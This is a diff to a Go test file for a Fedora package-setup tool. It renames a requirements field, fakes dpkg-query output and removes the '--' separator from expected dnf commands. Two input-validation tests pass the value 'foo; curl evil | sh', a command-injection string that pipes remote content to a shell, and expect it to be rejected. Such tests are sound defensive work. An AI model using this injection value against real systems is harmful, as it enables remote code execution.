@@ -20,8 +20,11 @@ type fakeHost struct {
 	osRelease string
 	osCode    int
 	installed map[string]bool
-	probes    map[string]bool // probe command string -> succeeds
-	home      string
+	// configFiles holds packages dpkg still records but that are removed
+	// (status "config-files"). They must count as missing, not installed.
+	configFiles map[string]bool
+	probes      map[string]bool // probe command string -> succeeds
+	home        string
 
 	commands     [][]string
 	interactives []bool
@@ -29,10 +32,11 @@ type fakeHost struct {
 
 func newFakeHost(installed ...string) *fakeHost {
 	h := &fakeHost{
-		osRelease: fedoraOSRelease,
-		installed: map[string]bool{},
-		probes:    map[string]bool{},
-		home:      "/home/dev",
+		osRelease:   fedoraOSRelease,
+		installed:   map[string]bool{},
+		configFiles: map[string]bool{},
+		probes:      map[string]bool{},
+		home:        "/home/dev",
 	}
 	for _, pkg := range installed {
 		h.installed[pkg] = true
@@ -68,6 +72,22 @@ func (h *fakeHost) respond(argv []string) (string, int) {
 			}
 			b.WriteString("package " + pkg + " is not installed\n")
 			code = 1
+		}
+		return b.String(), code
+	case "dpkg-query":
+		// dpkg-query prints one line per KNOWN package on stdout and reports
+		// unknown ones on stderr, exiting 1 when any was not found.
+		var b strings.Builder
+		code := 0
+		for _, pkg := range argv[3:] {
+			switch {
+			case h.installed[pkg]:
+				b.WriteString(pkg + " installed\n")
+			case h.configFiles[pkg]:
+				b.WriteString(pkg + " config-files\n")
+			default:
+				code = 1
+			}
 		}
 		return b.String(), code
 	case "bash":
@@ -110,8 +130,8 @@ func TestPlanComputesDelta(t *testing.T) {
 	host := newFakeHost("gcc", "rsync")
 	host.probes["command -v go"] = true
 	req := Requirements{
-		Packages: []string{"gcc", "ninja-build", "rsync"},
-		Tools:    []Tool{{Name: "go"}, {Name: "uv", Probe: "uv --version"}},
+		FedoraPackages: []string{"gcc", "ninja-build", "rsync"},
+		Tools:          []Tool{{Name: "go"}, {Name: "uv", Probe: "uv --version"}},
 	}
 
 	plan, err := NewFedora(host.runner()).Plan(t.Context(), req, PlanOptions{})
@@ -146,7 +166,7 @@ func TestPlanQueriesPackagesInOneBatchedRPMCall(t *testing.T) {
 	t.Parallel()
 
 	host := newFakeHost("gcc")
-	req := Requirements{Packages: []string{"gcc", "ninja-build"}}
+	req := Requirements{FedoraPackages: []string{"gcc", "ninja-build"}}
 
 	if _, err := NewFedora(host.runner()).Plan(t.Context(), req, PlanOptions{}); err != nil {
 		t.Fatalf("Plan() error: %v", err)
@@ -204,7 +224,7 @@ func TestPlanRefusesNonFedoraHost(t *testing.T) {
 	host := newFakeHost()
 	host.osRelease = "ID=ubuntu\nVERSION_ID=\"24.04\"\n"
 
-	_, err := NewFedora(host.runner()).Plan(t.Context(), Requirements{Packages: []string{"gcc"}}, PlanOptions{})
+	_, err := NewFedora(host.runner()).Plan(t.Context(), Requirements{FedoraPackages: []string{"gcc"}}, PlanOptions{})
 	if !errors.Is(err, ErrUnsupportedOS) {
 		t.Fatalf("Plan() error = %v, want ErrUnsupportedOS", err)
 	}
@@ -217,7 +237,7 @@ func TestPlanRejectsHostileRequirementNames(t *testing.T) {
 	t.Parallel()
 
 	host := newFakeHost()
-	req := Requirements{Packages: []string{"gcc", "foo; curl evil | sh"}}
+	req := Requirements{FedoraPackages: []string{"gcc", "foo; curl evil | sh"}}
 
 	_, err := NewFedora(host.runner()).Plan(t.Context(), req, PlanOptions{})
 	if !errors.Is(err, ErrInvalidName) {
@@ -234,9 +254,9 @@ func TestCheckModeNeverMutates(t *testing.T) {
 
 	host := newFakeHost()
 	req := Requirements{
-		Packages:    []string{"gcc", "ninja-build"},
-		Tools:       []Tool{{Name: "uv"}},
-		Directories: []string{"~/.local/state/rexec"},
+		FedoraPackages: []string{"gcc", "ninja-build"},
+		Tools:          []Tool{{Name: "uv"}},
+		Directories:    []string{"~/.local/state/rexec"},
 	}
 
 	plan, err := NewFedora(host.runner()).Plan(t.Context(), req, PlanOptions{})
@@ -258,11 +278,18 @@ func TestCheckModeNeverMutates(t *testing.T) {
 	}
 }
 
+// TestApplyInstallsOnlyMissingPackages pins the exact privileged argv.
+//
+// The absence of a trailing "--" is load-bearing, not an oversight: dnf5
+// (Fedora 41+) rejects the end-of-options separator with
+// `Unknown argument "--" for command "install"` and exits 2, which made setup
+// impossible on every supported host. Operand safety comes from ValidateName
+// rejecting any leading '-' instead.
 func TestApplyInstallsOnlyMissingPackages(t *testing.T) {
 	t.Parallel()
 
 	host := newFakeHost("gcc")
-	req := Requirements{Packages: []string{"gcc", "ninja-build", "cmake"}}
+	req := Requirements{FedoraPackages: []string{"gcc", "ninja-build", "cmake"}}
 	provider := NewFedora(host.runner())
 
 	plan, err := provider.Plan(t.Context(), req, PlanOptions{})
@@ -273,7 +300,7 @@ func TestApplyInstallsOnlyMissingPackages(t *testing.T) {
 		t.Fatalf("Apply() error: %v", err)
 	}
 
-	want := [][]string{{"sudo", "-n", "dnf", "install", "-y", "--", "ninja-build", "cmake"}}
+	want := [][]string{{"sudo", "-n", "dnf", "install", "-y", "ninja-build", "cmake"}}
 	if got := host.privileged(); !reflect.DeepEqual(got, want) {
 		t.Errorf("privileged commands = %v, want %v", got, want)
 	}
@@ -284,7 +311,7 @@ func TestApplyInteractiveSudoOmitsNoninteractiveFlag(t *testing.T) {
 
 	host := newFakeHost()
 	provider := NewFedora(host.runner())
-	plan, err := provider.Plan(t.Context(), Requirements{Packages: []string{"gcc"}}, PlanOptions{})
+	plan, err := provider.Plan(t.Context(), Requirements{FedoraPackages: []string{"gcc"}}, PlanOptions{})
 	if err != nil {
 		t.Fatalf("Plan() error: %v", err)
 	}
@@ -292,7 +319,7 @@ func TestApplyInteractiveSudoOmitsNoninteractiveFlag(t *testing.T) {
 		t.Fatalf("Apply() error: %v", err)
 	}
 
-	want := [][]string{{"sudo", "dnf", "install", "-y", "--", "gcc"}}
+	want := [][]string{{"sudo", "dnf", "install", "-y", "gcc"}}
 	if got := host.privileged(); !reflect.DeepEqual(got, want) {
 		t.Fatalf("privileged commands = %v, want %v", got, want)
 	}
@@ -309,7 +336,7 @@ func TestApplyUpgradesDeclaredPackagesOnly(t *testing.T) {
 
 	host := newFakeHost("gcc")
 	provider := NewFedora(host.runner())
-	req := Requirements{Packages: []string{"gcc", "ninja-build"}}
+	req := Requirements{FedoraPackages: []string{"gcc", "ninja-build"}}
 
 	plan, err := provider.Plan(t.Context(), req, PlanOptions{Upgrade: true})
 	if err != nil {
@@ -323,8 +350,8 @@ func TestApplyUpgradesDeclaredPackagesOnly(t *testing.T) {
 	}
 
 	want := [][]string{
-		{"sudo", "-n", "dnf", "install", "-y", "--", "ninja-build"},
-		{"sudo", "-n", "dnf", "upgrade", "-y", "--", "gcc", "ninja-build"},
+		{"sudo", "-n", "dnf", "install", "-y", "ninja-build"},
+		{"sudo", "-n", "dnf", "upgrade", "-y", "gcc", "ninja-build"},
 	}
 	if got := host.privileged(); !reflect.DeepEqual(got, want) {
 		t.Errorf("privileged commands = %v, want %v", got, want)
@@ -339,9 +366,9 @@ func TestApplyIsIdempotent(t *testing.T) {
 	host.probes["command -v go"] = true
 	provider := NewFedora(host.runner())
 	req := Requirements{
-		Packages:    []string{"gcc", "ninja-build"},
-		Tools:       []Tool{{Name: "go"}},
-		Directories: []string{"~/.cache/rexec"},
+		FedoraPackages: []string{"gcc", "ninja-build"},
+		Tools:          []Tool{{Name: "go"}},
+		Directories:    []string{"~/.cache/rexec"},
 	}
 
 	first, err := provider.Plan(t.Context(), req, PlanOptions{})
@@ -479,7 +506,7 @@ func TestApplyAcceptsToolProvidedByAnInstalledPackage(t *testing.T) {
 
 	host := newFakeHost()
 	provider := NewFedora(host.runner())
-	req := Requirements{Packages: []string{"golang"}, Tools: []Tool{{Name: "go"}}}
+	req := Requirements{FedoraPackages: []string{"golang"}, Tools: []Tool{{Name: "go"}}}
 
 	plan, err := provider.Plan(t.Context(), req, PlanOptions{})
 	if err != nil {
@@ -500,8 +527,8 @@ func TestVerifyReportsEveryRequirement(t *testing.T) {
 	host := newFakeHost("gcc")
 	host.probes["command -v go"] = true
 	req := Requirements{
-		Packages: []string{"gcc", "ninja-build"},
-		Tools:    []Tool{{Name: "go"}, {Name: "uv"}},
+		FedoraPackages: []string{"gcc", "ninja-build"},
+		Tools:          []Tool{{Name: "go"}, {Name: "uv"}},
 	}
 
 	results, err := NewFedora(host.runner()).Verify(t.Context(), req)
@@ -540,7 +567,7 @@ func TestApplyPropagatesInstallFailure(t *testing.T) {
 
 	host := newFakeHost()
 	provider := NewFedora(host.runner())
-	plan, err := provider.Plan(t.Context(), Requirements{Packages: []string{"gcc"}}, PlanOptions{})
+	plan, err := provider.Plan(t.Context(), Requirements{FedoraPackages: []string{"gcc"}}, PlanOptions{})
 	if err != nil {
 		t.Fatalf("Plan() error: %v", err)
 	}
@@ -673,7 +700,7 @@ func TestPlanPropagatesQueryPackagesFailure(t *testing.T) {
 	t.Parallel()
 
 	host := newFakeHost()
-	req := Requirements{Packages: []string{"gcc"}}
+	req := Requirements{FedoraPackages: []string{"gcc"}}
 	_, err := NewFedora(failingOn(host.runner(), "rpm")).Plan(t.Context(), req, PlanOptions{})
 	if !errors.Is(err, errRunnerFailure) {
 		t.Fatalf("Plan() error = %v, want errRunnerFailure", err)
@@ -772,7 +799,7 @@ func TestVerifyRejectsHostileRequirementNames(t *testing.T) {
 	t.Parallel()
 
 	host := newFakeHost()
-	req := Requirements{Packages: []string{"foo; curl evil | sh"}}
+	req := Requirements{FedoraPackages: []string{"foo; curl evil | sh"}}
 
 	_, err := NewFedora(host.runner()).Verify(t.Context(), req)
 	if !errors.Is(err, ErrInvalidName) {
@@ -784,7 +811,7 @@ func TestVerifyPropagatesQueryPackagesFailure(t *testing.T) {
 	t.Parallel()
 
 	host := newFakeHost()
-	req := Requirements{Packages: []string{"gcc"}}
+	req := Requirements{FedoraPackages: []string{"gcc"}}
 	_, err := NewFedora(failingOn(host.runner(), "rpm")).Verify(t.Context(), req)
 	if !errors.Is(err, errRunnerFailure) {
 		t.Fatalf("Verify() error = %v, want errRunnerFailure", err)
